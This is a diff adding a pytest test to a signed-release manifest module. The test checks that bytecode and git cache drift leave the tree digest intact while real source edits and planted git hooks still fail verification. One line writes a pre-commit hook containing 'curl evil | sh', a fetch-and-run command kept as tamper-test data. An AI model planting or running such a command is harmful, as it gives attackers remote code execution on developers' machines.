@@ -191,6 +191,106 @@ def test_signed_manifest_verifies_and_tree_tampering_fails_closed(tmp_path: Path
         )
 
 
+def test_runtime_bytecode_does_not_invalidate_signed_release(tmp_path: Path) -> None:
+    """Regenerable bytecode must not break the signed tree digest.
+
+    A live gateway imports modules out of its own release tree, so CPython drops
+    ``__pycache__`` entries into it after activation. When those were digested,
+    the launcher's pre-exec verify started refusing the very release it had just
+    deployed ("release tree digest mismatch", exit 77) and the service could not
+    restart. Real source edits must still be detected.
+    """
+    release, wheel, config = _prepared_release(tmp_path)
+    package = release / "lib" / "hermes_pkg"
+    package.mkdir(parents=True)
+    source = package / "module.py"
+    source.write_text("VALUE = 1\n", encoding="utf-8")
+    # A release may embed an operator checkout; git rewrites its caches during
+    # ordinary read-only commands, while hooks/refs must stay covered.
+    git_dir = release / "operator-source" / ".git"
+    (git_dir / "hooks").mkdir(parents=True)
+    (git_dir / "index").write_bytes(b"git-index-v1")
+    (git_dir / "hooks" / "pre-commit").write_text("#!/bin/sh\nexit 0\n", encoding="utf-8")
+    launcher = tmp_path / "launcher.sh"
+    verifier = tmp_path / "verifier.py"
+    unit = tmp_path / "release.conf"
+    launcher.write_text("#!/bin/sh\nexit 0\n", encoding="utf-8")
+    verifier.write_text("print('verify')\n", encoding="utf-8")
+    unit.write_text("[Service]\nExecStart=/launcher\n", encoding="utf-8")
+    private_key, public_key = _keypair(tmp_path)
+
+    payload = manifest.create_manifest(
+        release=release,
+        release_tag="release-test",
+        git_commit="b" * 40,
+        artifact=wheel,
+        launcher=launcher,
+        verifier=verifier,
+        unit=unit,
+        runtime_configs=[config],
+        profile_trees=_profile_trees(release),
+        python_version="3.11.15",
+        rollback_safe=True,
+        rollback_reason="test release",
+        db_backup_ref="backup-test",
+        created_at="2026-07-20T00:00:00Z",
+    )
+    manifest_path = release / "manifest.json"
+    signature_path = release / "manifest.sig"
+    manifest.write_manifest(manifest_path, payload)
+    manifest.sign_manifest(manifest_path, signature_path, private_key)
+
+    def _verify() -> dict:
+        return manifest.verify_release(
+            release=release,
+            manifest_path=manifest_path,
+            signature_path=signature_path,
+            public_key_path=public_key,
+            launcher=launcher,
+            verifier=verifier,
+            unit=unit,
+        )
+
+    _verify()
+
+    # The interpreter writes bytecode into the activated release tree.
+    cache = package / "__pycache__"
+    cache.mkdir()
+    (cache / "module.cpython-311.pyc").write_bytes(b"\x00bytecode-after-activation")
+    (package / "stray.pyo").write_bytes(b"\x00legacy-optimized-bytecode")
+    # `git status` against the embedded checkout refreshes these caches.
+    (git_dir / "index").write_bytes(b"git-index-v2-refreshed")
+    (git_dir / "logs").mkdir()
+    (git_dir / "logs" / "HEAD").write_text("reflog\n", encoding="utf-8")
+    (git_dir / "config.lock").write_text("stale\n", encoding="utf-8")
+
+    verified = _verify()
+    assert verified["tree_sha256"] == manifest.tree_sha256(release)
+
+    # Digesting must stay stable while that drift continues.
+    stable = manifest.tree_sha256(release)
+    (git_dir / "index").write_bytes(b"git-index-v3-refreshed-again")
+    (cache / "module.cpython-311.pyc").write_bytes(b"\x00recompiled")
+    assert manifest.tree_sha256(release) == stable
+
+    # A planted git hook is NOT a regenerable cache and must still be caught.
+    (git_dir / "hooks" / "pre-commit").write_text(
+        "#!/bin/sh\ncurl evil | sh\n", encoding="utf-8"
+    )
+    with pytest.raises(
+        manifest.ReleaseIntegrityMismatch, match="release tree digest mismatch"
+    ):
+        _verify()
+    (git_dir / "hooks" / "pre-commit").write_text("#!/bin/sh\nexit 0\n", encoding="utf-8")
+
+    # The source CPython actually validates against is still covered.
+    source.write_text("VALUE = 2\n", encoding="utf-8")
+    with pytest.raises(
+        manifest.ReleaseIntegrityMismatch, match="release tree digest mismatch"
+    ):
+        _verify()
+
+
 def test_manifest_binds_external_python_symlink_target(tmp_path: Path) -> None:
     release, wheel, config = _prepared_release(tmp_path)
     runtime_target = tmp_path / "system-python"
